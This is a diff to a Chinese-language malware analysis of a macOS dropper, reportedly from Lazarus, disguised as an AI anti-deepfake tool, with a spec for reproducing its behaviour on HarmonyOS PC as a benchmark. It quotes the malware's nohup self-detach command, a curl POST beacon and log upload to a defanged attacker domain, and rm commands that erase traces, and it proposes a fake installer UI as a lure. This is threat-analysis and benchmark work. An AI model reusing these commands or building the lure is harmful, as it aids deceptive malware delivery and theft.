@@ -21,6 +21,8 @@ analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_VERIFIED
 audit_date: 2026-12-07
+behavior_5class: "其他社工投递"
+harmony_demo_mapping: "其他社工投递（假安全工具 dropper）：模拟冒充「AI 反深度伪造安全工具 check_bot_m」的安装脚本，运行后无可见窗口，nohup 后台分离释放内层脚本，向 hxxps://deep-ai-detect[.]xyz/guard-launcher-result 上报状态（X-Guard-Platform: macos），随后清理 /var/tmp 工作目录与状态文件；鸿蒙 PC 侧用后台任务 + 网络上报 + 文件自清理演示（KEEP_BACKGROUND_RUNNING 类能力），不索取敏感权限"
 ---
 # macOS 2026-06 朝鲜 Lazarus 伪造 AI 反深度伪造工具 check_bot_m（28 KB Bash 释放 deepfake_guard_run.sh + X-Guard-Platform:macos 上报 + 60 秒自毁清理实样）
 
@@ -72,3 +74,29 @@ audit_date: 2026-12-07
 - 脚本头部定义 LAUNCHER_RESULT_URL 为 hxxps://deep-ai-detect[.]xyz/guard-launcher-result，并以 curl -sk POST 上报平台与执行结果。
 - 文本尾部存在 while 循环（n<60，sleep 1）持续删除 /var/tmp/upda_m、/var/tmp/.kdm.* 与 ${0} 自身，属 60 秒自毁清理。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`其他社工投递`
+- **方案 A 归属赛道**：`APT攻击`（细分类型：`rat_loader_dropper`）
+- **对应鸿蒙 PC 模拟目标**：其他社工投递（假安全工具 dropper）：模拟冒充「AI 反深度伪造安全工具 check_bot_m」的安装脚本，运行后无可见窗口，nohup 后台分离释放内层脚本，向 hxxps://deep-ai-detect[.]xyz/guard-launcher-result 上报状态（X-Guard-Platform: macos），随后清理 /var/tmp 工作目录与状态文件；鸿蒙 PC 侧用后台任务 + 网络上报 + 文件自清理演示（KEEP_BACKGROUND_RUNNING 类能力），不索取敏感权限
+- **界面诱骗规格（UI 复现要素）**：[实测字节] 本脚本无 GUI 窗口、无弹窗文案、无按钮——运行后以 nohup 自我分离，终端无可视交互；[MD 记载/同族参考] 外层以「AI 反深度伪造安全工具 check_bot_m」为名投递（28 KB Bash），诱导用户以为安装了安全防护工具；鸿蒙复现建议做「安全工具安装向导」外壳 UI（工具名/盾牌图标/进度条），脚本本体只演示后台分离与自删
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): [MD 记载/同族参考] 朝鲜 Lazarus 以「AI 反深度伪造安全工具 check_bot_m」为名投递 28 KB bash 安装器，诱导用户运行；本 deep_gt 无外层投递字节
+- Step 2 (身份伪装/绕过): [实测字节] 纯 bash 无签名无 Mach-O；脚本设置 NVDG_DETACHED=1 并 nohup bash "$0" "$@" >/dev/null 2>&1 & 自我后台分离，父进程轮询 .launcher.status 等待 payload_ready
+- Step 3 (诱骗界面与交互): [实测字节] 无 GUI 弹窗，运行后无可见窗口；[MD 记载] 投递层以假 AI 安全工具名义诱导，利用用户「安装安全工具」心理完成执行
+- Step 4 (关键系统API/命令调用): [实测字节] curl -sk -X POST -H "Content-Type: application/json" -H "X-Guard-Platform: macos" -d '{"ok":...,"platform":"macos"}' hxxps://deep-ai-detect[.]xyz/guard-launcher-result；decrypted 片段显示 GUARD_DIR="/var/tmp/deepfake_guard_work"、GUARD_LOG_UPLOAD_URL="hxxps://deep-a..."，释放 deepfake_guard_run.sh 并上传日志
+- Step 5 (窃密/持久化/外传): [实测字节] 状态/日志经 HTTPS 上报至 deep-ai-detect[.]xyz；随后自毁清理 rm -f /var/tmp/deepfake_guard[.]launcher[.]status /var/tmp/[.]kdm[.]*，删除工作目录与日志痕迹（60 秒计时为 MD 记载）
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- text_preview：LAUNCHER_RESULT_URL="hxxps://deep-ai-detect[.]xyz/guard-launcher-result" + curl -sk -X POST -H "X-Guard-Platform: macos" 的 JSON 状态上报
+- text_preview：NVDG_DETACHED=1、nohup bash "$0" "$@" >/dev/null 2>&1 & 与 .launcher.status 轮询（后台分离与状态握手）
+- decrypted(base64_or_gzip) 片段：GUARD_DIR="/var/tmp/deepfake_guard_work"、GUARD_LOG_UPLOAD_URL="hxxps://deep-a..."（内层工作目录与日志上传端点）
+- decrypted 片段：rm -f /var/tmp/deepfake_guard[.]launcher[.]status /var/tmp/[.]kdm[.]*（自删除痕迹清理）
+
+> **静态 vs 动态边界诚实声明**：28 KB bash 与 base64/gzip 解密片段全明文，后台分离、状态/日志上报、自删除均为字节级实证；「check_bot_m / AI 反深度伪造工具」外层命名与投递话术来自现有 MD 记载而非本轮字节，60 秒自毁计时未在 deep_gt 中逐字出现，按 MD 记载标注，未冒充静态直出。
+<!-- HARMONYOS_REPRO_END -->
